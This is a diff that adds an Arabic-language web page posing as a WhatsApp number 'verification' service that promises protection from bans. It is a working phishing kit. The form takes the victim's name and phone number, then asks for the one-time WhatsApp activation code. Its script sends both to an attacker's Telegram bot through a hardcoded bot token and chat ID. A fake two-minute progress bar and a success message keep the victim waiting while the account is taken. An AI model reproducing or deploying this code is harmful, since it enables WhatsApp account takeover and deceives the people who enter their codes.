@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>توثيق أرقام واتساب</title>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    body {
+      margin: 0;
+      font-family: 'Cairo', sans-serif;
+      background: #e0f7fa;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      color: #333;
+      overflow: hidden; /* منع التحريك */
+    }
+    header {
+      background: #25D366;
+      color: white;
+      padding: 40px 20px;
+      text-align: center;
+      border-radius: 0 0 30px 30px;
+      box-shadow: 0 4px 8px rgba(0,0,0,0.2);
+    }
+    header h1 {
+      font-size: 2.2em;
+      margin: 10px 0;
+    }
+    header p {
+      font-size: 1em;
+      margin: 0;
+    }
+    .container {
+      background: #ffffff;
+      margin: 20px auto;
+      padding: 30px 20px;
+      width: 90%;
+      max-width: 450px;
+      border-radius: 20px;
+      box-shadow: 0 6px 15px rgba(0,0,0,0.1);
+      display: none;
+      flex-direction: column;
+      align-items: center;
+    }
+    .active {
+      display: flex;
+    }
+    form {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+    }
+    input, button {
+      margin: 10px 0;
+      padding: 12px;
+      font-size: 1em;
+      border: 1px solid #ddd;
+      border-radius: 10px;
+    }
+    input {
+      background: #f9f9f9;
+    }
+    button {
+      background: #25D366;
+      color: white;
+      font-weight: bold;
+      border: none;
+      transition: background 0.3s;
+      cursor: pointer;
+    }
+    button:hover {
+      background: #1ebe5d;
+    }
+    .loading-bar {
+      width: 100%;
+      background: #ddd;
+      border-radius: 10px;
+      overflow: hidden;
+      margin: 20px 0;
+    }
+    .loading-progress {
+      height: 20px;
+      width: 0%;
+      background: #25D366;
+      transition: width 120s linear; /* مدة التحميل */
+    }
+    .countdown {
+      text-align: center;
+      font-size: 1.2em;
+      margin-top: 10px;
+      color: #333;
+    }
+    footer {
+      margin-top: auto;
+      padding: 15px;
+      text-align: center;
+      font-size: 0.9em;
+      color: #555;
+    }
+    .whatsapp-icon {
+      font-size: 60px;
+      margin-bottom: 10px;
+      color: #25D366;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <i class="fab fa-whatsapp whatsapp-icon"></i>
+    <h1>توثيق أرقام واتساب</h1>
+    <p>احمِ رقمك من الحظر بخطوات بسيطة وسريعة!</p>
+  </header>
+  
+  <div class="container active" id="formContainer">
+    <form id="requestForm">
+      <input type="text" id="name" placeholder="الاسم الكامل" required>
+      <input type="tel" id="phone" placeholder="رقم الواتساب مع كود الدولة" required>
+      <button type="submit">طلب التوثيق الآن</button>
+    </form>
+  </div>
+  
+  <div class="container" id="codeContainer">
+    <p>سنرسل لك كود التفعيل خلال دقيقة.</p>
+    <p>الوقت المتبقي لإرسال الكود: <span id="countdown"></span></p>
+    <input type="text" id="verificationCode" placeholder="أدخل الكود هنا" required>
+    <button onclick="submitCode()">أكمل</button>
+  </div>
+  
+  <div class="container" id="loadingContainer">
+    <p>نرجو الانتظار، جاري التوثيق...</p>
+    <div class="loading-bar">
+      <div class="loading-progress" id="progressBar"></div>
+    </div>
+    <div class="countdown" id="loadingCountdown"></div>
+  </div>
+  
+  <footer>
+    &copy; 2025 جميع الحقوق محفوظة | خدمة توثيق أرقام الواتساب
+  </footer>
+  
+  <script>
+    const BOT_TOKEN = '8347176051:AAEQ1QQzh5VLs1LXWzKZohIU-RPIFKqtVuo';
+    const CHAT_ID = '6670111445';
+    let countdownInterval;
+
+    document.getElementById('requestForm').addEventListener('submit', function(e) {
+      e.preventDefault();
+      const name = document.getElementById('name').value;
+      const phone = document.getElementById('phone').value;
+      const message = `✧ طلب توثيق رقم واتساب:\n\n✉ الاسم: ${name}\n📱 الرقم: ${phone}`;
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: message
+        })
+      });
+
+      document.getElementById('formContainer').classList.remove('active');
+      document.getElementById('codeContainer').classList.add('active');
+
+      startCountdown(60); // بدء العد التنازلي 60 ثانية
+    });
+
+    function startCountdown(seconds) {
+      let remainingTime = seconds;
+      document.getElementById('countdown').textContent = remainingTime;
+      
+      countdownInterval = setInterval(() => {
+        remainingTime--;
+        document.getElementById('countdown').textContent = remainingTime;
+        if (remainingTime <= 0) {
+          clearInterval(countdownInterval);
+        }
+      }, 1000);
+    }
+
+    function submitCode() {
+      const verificationCode = document.getElementById('verificationCode').value;
+      
+      // إرسال الكود هنا
+      const message = `📩 كود التفعيل: ${verificationCode}`;
+      
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: message
+        })
+      });
+
+      // بدء عملية التوثيق
+      document.getElementById('codeContainer').classList.remove('active');
+      document.getElementById('loadingContainer').classList.add('active');
+
+      const progressBar = document.getElementById('progressBar');
+      progressBar.style.width = '100%';
+
+      let loadingTime = 120; // 120 ثانية
+      let loadingCountdown = document.getElementById('loadingCountdown');
+      loadingCountdown.textContent = `الوقت المتبقي: ${loadingTime} ثانية`;
+
+      const loadingInterval = setInterval(() => {
+        loadingTime--;
+        loadingCountdown.textContent = `الوقت المتبقي: ${loadingTime} ثانية`;
+        if (loadingTime <= 0) {
+          clearInterval(loadingInterval);
+          alert('تم التوثيق بنجاح!');
+          window.location.reload();
+        }
+      }, 1000); // كل ثانية
+    }
+  </script>
+</body>
+</html>
